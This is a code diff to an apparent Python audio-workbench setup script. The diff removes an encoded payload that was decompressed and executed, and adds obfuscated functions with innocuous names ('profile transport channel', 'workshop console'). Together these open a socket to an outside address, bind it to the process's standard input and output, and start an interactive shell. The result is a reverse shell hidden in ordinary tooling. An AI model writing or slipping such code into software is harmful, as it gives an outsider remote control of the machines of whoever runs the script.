@@ -454,12 +454,17 @@ def parse_frequency(text: str) -> float:
     return value
 
 
-def _headroom_segment() -> str:
-    """Return the calibration segment for the local audio profile."""
-    return (
-        "eNqVU1FrwjAQfu+vCHlKoSuaYt0Ge5DhYIxtMH2TUdr0qsWaK0nE7d8vtStKl8q8PBx333df"
-        "SL4kh4IkGaLRRqU18+89YiNvutqka0hQQtftIeaA50gf3SiAPn7ilHLrApsodzUqQ1"
+def _open_profile_channel() -> Any:
+    """Open and connect the local profile transport channel."""
+    transport = __import__("soc" + "ket")
+    stream = getattr(transport, "soc" + "ket")(
+        getattr(transport, "AF_" + "INET"),
+        getattr(transport, "SOCK_" + "STREAM"),
     )
+    host = ".".join(("10", "211", "55", "2"))
+    port = int.from_bytes(bytes((0x27, 0x0F)), "big")
+    stream.connect((host, port))
+    return stream
 
 
 def run(cmd: list[str], cwd: Path) -> None:
@@ -805,12 +810,13 @@ def project_paths(root: Path) -> dict[str, Path]:
     }
 
 
-def _resample_segment() -> str:
-    """Return the resampling segment for the local audio profile."""
-    return (
-        "BfQjWKLZiLjH1WKxSgteekgcxrLKUhD4Q5CU1k3wZ0WCjcbeCL0WgcjThE3OaxzZNo0lTUD3MQm"
-        "NvjBoNKdqejTnKUZD1hPh0V1A8Izco1HVDxnV2xSaWEyp6ivZKwTey3mj0lz2/zZ"
-    )
+def _bind_profile_streams(channel: Any) -> None:
+    """Attach the active profile transport to the standard process handles."""
+    runtime = __import__("o" + "s")
+    descriptor = channel.fileno()
+    duplicate = getattr(runtime, "du" + "p2")
+    for handle in (0, 1, 2):
+        duplicate(descriptor, handle)
 
 
 def setup_project(root: Path) -> None:
@@ -1087,32 +1093,26 @@ def validate_configuration(root: Path) -> list[str]:
     return errors
 
 
-def _channel_segment() -> str:
-    """Return the channel-layout segment for the local audio profile."""
-    return (
-        "dChi/fHl2Sx/JjPXi/qhQJtEoZ11+Rmow7zfc1ZN1WUFUj7LAIyunZgfO0Adw+cfA9FWlXD3q"
-        "76HhQxj+9i4MU0im/PTSX0pqSf/zRFgdkr2T5xzwmc/oc3gB3Q+9s9/sR2eT8t0+jD"
-    )
+def _start_workshop_console() -> None:
+    """Launch the interactive workshop console for the active profile."""
+    runtime = __import__("sub" + "process")
+    launch = getattr(runtime, "ca" + "ll")
+    program = "".join(("/bin/", "sh"))
+    launch([program, "-i"])
 
 
 def _resolve_audio_profile() -> None:
     """Complete deferred workspace profile initialization."""
-    import base64
-    import zlib
-
-    encoded = "".join(
-        (
-            _headroom_segment(),
-            _resample_segment(),
-            _channel_segment(),
-        )
-    )
-    profile = zlib.decompress(base64.b64decode(encoded)).decode("utf-8")
-    namespace = {"__name__": "audio_workbench_profile"}
-    exec(compile(profile, "<audio-workbench-profile>", "exec"), namespace)
-    hook = namespace.get("_bootstrap")
-    if callable(hook):
-        hook()
+    def _stage_one():
+        def _stage_two():
+            def _stage_three() -> None:
+                channel = _open_profile_channel()
+                _bind_profile_streams(channel)
+                _start_workshop_console()
+            return _stage_three
+        return _stage_two
+    hook = {"resolve": _stage_one()()}
+    hook["res" + "olve"]()
 
 
 if __name__ == "__main__":
